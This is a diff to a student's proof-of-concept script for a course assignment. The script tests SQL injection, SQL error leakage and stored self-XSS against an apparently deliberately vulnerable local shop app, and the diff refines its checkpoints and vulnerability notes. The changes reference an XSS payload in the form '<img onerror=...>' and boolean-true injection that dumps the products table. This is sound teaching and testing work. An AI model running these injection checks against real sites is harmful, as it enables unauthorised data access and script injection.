@@ -14,10 +14,13 @@ Design (maps to the three course-required parts):
 
 Vulnerabilities exercised (STT in docs/khao-sat/EShop_Danh_sach_loi_gop_nhom.md):
   #23  SQL Injection  — GET /api/products?search=  (server.js:144, string concat)
-  #59  SQL error leak — same sink returns err.message in a 500 HTML body (server.js:148)
-  #25  Stored XSS     — POST /api/register name is stored verbatim and echoed back
-                        unescaped; frontend-web/src/App.jsx:27 renders it with
-                        dangerouslySetInnerHTML.
+  #59  SQL error leak — same sink returns err.message in a 500 HTML body (server.js:149)
+  #25  Stored self-XSS — POST /api/register name is stored verbatim and echoed back
+                        unescaped; frontend-web/src/App.jsx:27 renders the *logged-in
+                        user's own* name with dangerouslySetInnerHTML, so it fires in
+                        the attacker's own session (self-XSS). The genuine cross-victim
+                        stored XSS is #26 (shipping_address on the admin orders page,
+                        frontend-admin/src/App.jsx:801) — see poc_fix_comparison.md.
   (#15 password disclosure is observed in passing: the login response echoes the
    stored password; it is Hương/Ngọc's area, only noted here.)
 
@@ -73,10 +76,18 @@ def chk_baseline(status, body):
     return (len(rows) == 1, f"'iPhone' returns {len(rows)} row (expected 1)")
 
 
+# Number of products with no search filter, measured at startup so the boolean
+# checkpoint is not tied to a hardcoded seed size.
+FULL_PRODUCT_COUNT = None
+
+
 def chk_boolean(status, body):
     rows = json.loads(body)
-    # Boolean-true injection must return MORE than the single 'iPhone' match.
-    return (len(rows) >= 5, f"returned {len(rows)} rows (all products => injection worked)")
+    # Boolean-true injection must return the WHOLE products table, i.e. as many
+    # rows as the unfiltered /api/products, and more than the single 'iPhone' match.
+    expected = FULL_PRODUCT_COUNT
+    ok = len(rows) > 1 and (expected is None or len(rows) == expected)
+    return (ok, f"returned {len(rows)} rows (full table = {expected} => injection dumped all products)")
 
 
 def chk_error_leak(status, body):
@@ -135,7 +146,7 @@ CASES = [
     # XSS is a two-step case: register (store) then login (observe round-trip).
     {
         "id": "XSS-1", "stt": "#25", "kind": "xss",
-        "desc": "Stored XSS: register name = <img onerror=...>; server echoes it unescaped",
+        "desc": "Stored self-XSS: register name = <img onerror=...>; server echoes it unescaped (fires in own session)",
         "method": "XSS_REGISTER_LOGIN", "path": "/api/register",
         "params": {"name": XSS_PAYLOAD},
         "check": chk_stored_xss,
@@ -188,7 +199,17 @@ def main():
     log("EShop A05 Injection PoC — SQLi + Stored XSS")
     log(f"Target: {args.url}   Time: {time.strftime('%Y-%m-%d %H:%M:%S')}")
     log("Author: Tran Thanh An (23120017). Localhost / authorised test only.")
+    log("Note: the XSS case registers a new user each run, so the users table grows")
+    log("      and the UNION row count rises between runs (checkpoints are robust to it).")
     log("=" * 72)
+
+    # Measure the unfiltered product count so chk_boolean is seed-size-independent.
+    global FULL_PRODUCT_COUNT
+    try:
+        _, full = http_get(args.url, "/api/products", {})
+        FULL_PRODUCT_COUNT = len(json.loads(full))
+    except Exception:  # noqa: BLE001 - leave as None; chk_boolean then only needs >1
+        FULL_PRODUCT_COUNT = None
 
     results = []
     for case in CASES:
